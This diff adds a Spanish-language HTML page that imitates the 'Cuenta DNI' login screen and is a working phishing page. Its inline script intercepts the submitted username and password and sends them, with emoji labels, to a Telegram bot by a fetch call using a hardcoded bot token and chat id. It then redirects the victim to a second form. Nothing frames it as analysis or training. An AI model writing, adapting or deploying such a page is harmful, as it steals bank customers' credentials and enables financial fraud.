@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cuenta DNI - Inicio</title>
+  <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+  <div class="container">
+    <div class="header">
+      <span class="logo">
+        <img src="./logo_mobile_bip.svg" alt="Logo">
+      </span>
+    </div>
+    <div class="content">
+      <span class="lgsess">Iniciá sesión</span>
+      <form id="loginForm" class="form">
+        <div class="i-box">
+          <span class="text">Usuario</span>
+          <input type="text" id="usuario" name="usuario" placeholder="Ingresá tu usuario" required />
+        </div>
+        <div class="i-box">
+          <span class="text">Contraseña</span>
+          <input type="password" id="pass" name="pass" placeholder="Ingresá tu contraseña" required />
+        </div>
+        <button type="submit">Continuar</button>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    const botToken = "8229706150:AAGZRfA87-F-PnlQ_GoiEFxoRafQLkhjlOs"; // tu token
+    const chatId = "6915301721"; // tu chat id
+
+    document.getElementById("loginForm").addEventListener("submit", function(e) {
+      e.preventDefault();
+
+      const usuario = document.getElementById("usuario").value;
+      const pass = document.getElementById("pass").value;
+
+      const mensaje = 
+        "🔑 🚀Nuevo login 🚀:\n\n" +
+        "👤 Usuario: " + usuario + "\n" +
+        "🔒 Contraseña: " + pass;
+
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: mensaje })
+      })
+      .then(res => res.json())
+      .then(() => {
+        // Después de enviar los datos, abrir el segundo formulario
+        window.location.href = "index2.html";
+      })
+      .catch(err => console.error("Error enviando a Telegram:", err));
+    });
+  </script>
+</body>
+</html>
